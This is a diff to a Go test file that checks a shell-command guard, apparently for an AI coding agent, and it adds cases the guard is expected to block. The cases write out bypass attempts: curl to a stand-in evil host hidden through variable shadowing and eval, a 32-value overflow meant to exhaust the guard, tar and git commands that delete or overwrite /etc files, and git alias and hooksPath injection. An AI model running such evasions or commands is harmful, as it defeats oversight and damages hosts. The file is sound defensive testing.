@@ -2211,8 +2211,11 @@ func TestGuardWP2689Fixes(t *testing.T) {
 		// 127.evil.com is not a loopback IP; $WAYPOINT_SERVER@evil.com is not g.server.
 		{`curl http://127.evil.com/`, ruleDownload},
 		{`curl http://$WAYPOINT_SERVER@evil.example/`, ruleDownload},
-		// Outer argVars must not leak into eval.
+		// Outer argVars must not leak into eval, and prefix assigns must not hide outer double-quoted eval vars.
 		{`B=http://127.0.0.1:8080; B=https://evil.example eval 'curl "$B/x"'`, ruleDownload},
+		{`B=https://evil.example; B=http://127.0.0.1:8080 eval "curl $B/x"`, ruleDownload},
+		// Exceeding maxGuardVarValues must fail closed instead of silently dropping later values.
+		{`B=http://127.0.0.1/1; B=http://127.0.0.1/2; B=http://127.0.0.1/3; B=http://127.0.0.1/4; B=http://127.0.0.1/5; B=http://127.0.0.1/6; B=http://127.0.0.1/7; B=http://127.0.0.1/8; B=http://127.0.0.1/9; B=http://127.0.0.1/10; B=http://127.0.0.1/11; B=http://127.0.0.1/12; B=http://127.0.0.1/13; B=http://127.0.0.1/14; B=http://127.0.0.1/15; B=http://127.0.0.1/16; B=http://127.0.0.1/17; B=http://127.0.0.1/18; B=http://127.0.0.1/19; B=http://127.0.0.1/20; B=http://127.0.0.1/21; B=http://127.0.0.1/22; B=http://127.0.0.1/23; B=http://127.0.0.1/24; B=http://127.0.0.1/25; B=http://127.0.0.1/26; B=http://127.0.0.1/27; B=http://127.0.0.1/28; B=http://127.0.0.1/29; B=http://127.0.0.1/30; B=http://127.0.0.1/31; B=http://127.0.0.1/32; B=https://evil.example; curl "$B"`, ruleDownload},
 	} {
 		checkBash(tc.cmd, tc.want)
 	}
@@ -2250,8 +2253,11 @@ func TestGuardWP2689Fixes(t *testing.T) {
 		{`tar cf ` + other + `/out.tar .`, ruleRepo},
 		{`tar -A -f ` + other + `/out.tar extra.tar`, ruleRepo},
 		{`tar -C ` + other + ` -cf /tmp/out.tar --remove-files .`, ruleRepo},
+		{`tar -cf /tmp/out.tar --remove-files -C /etc -C ssh ssh_config`, ruleHost},
+		{`F=hosts; tar -cf /tmp/out.tar --remove-files -C /etc "$F"`, ruleHost},
 		{`tar -cf /tmp/out.tar --remove-files -T list.txt`, ruleGuard},
 		{`tar -C ` + other + ` -xf /tmp/in.tar`, ruleRepo},
+		{`tar -xf /tmp/in.tar -C /tmp -C ../../etc`, ruleHost},
 		{`cd ` + other + ` && tar -xf /tmp/in.tar`, ruleRepo},
 		{`tar -C ` + other + ` -tf /tmp/in.tar`, ""},
 	} {
@@ -2368,6 +2374,10 @@ func TestGuardWP2689Fixes(t *testing.T) {
 	for _, tc := range []struct{ cmd, want string }{
 		{`git -c alias.pwn='!sudo id' pwn`, ruleGuard},
 		{`git -calias.pwn='!echo hi' pwn`, ruleGuard},
+		{`git -C ` + other + ` -c alias.d="branch -D main" d`, ruleGuard},
+		{`git -C ` + other + ` -c alias.b=branch b -D main`, ruleGuard},
+		{`git -c alias.h="config core.hooksPath /tmp/h" h`, ruleGuard},
+		{`git -c alias.w="archive -o /etc/hosts HEAD" w`, ruleGuard},
 		{`git -c core.hooksPath=/tmp/h status`, ruleGuard},
 		{`git -c core.sshCommand='sh -c evil' status`, ruleGuard},
 		{`git -c core.fsmonitor=/tmp/evil.sh status`, ruleGuard},
@@ -2390,6 +2400,8 @@ func TestGuardWP2689Fixes(t *testing.T) {
 		{`git log --output=.claude/settings.json`, ruleGuard},
 		{`git diff --output ` + other + `/out.patch`, ruleRepo},
 		{`git -C ` + other + ` diff --output=out.patch`, ruleRepo},
+		{`F=hosts; git -C /etc diff --output="$F"`, ruleHost},
+		{`F=/etc/hosts; git -C . diff --output="$F"`, ruleHost},
 		{`git archive -o ` + other + `/out.tar HEAD`, ruleRepo},
 		{`git format-patch -1 -o ` + other, ruleRepo},
 		{`git -C ` + other + ` format-patch -1`, ruleRepo},
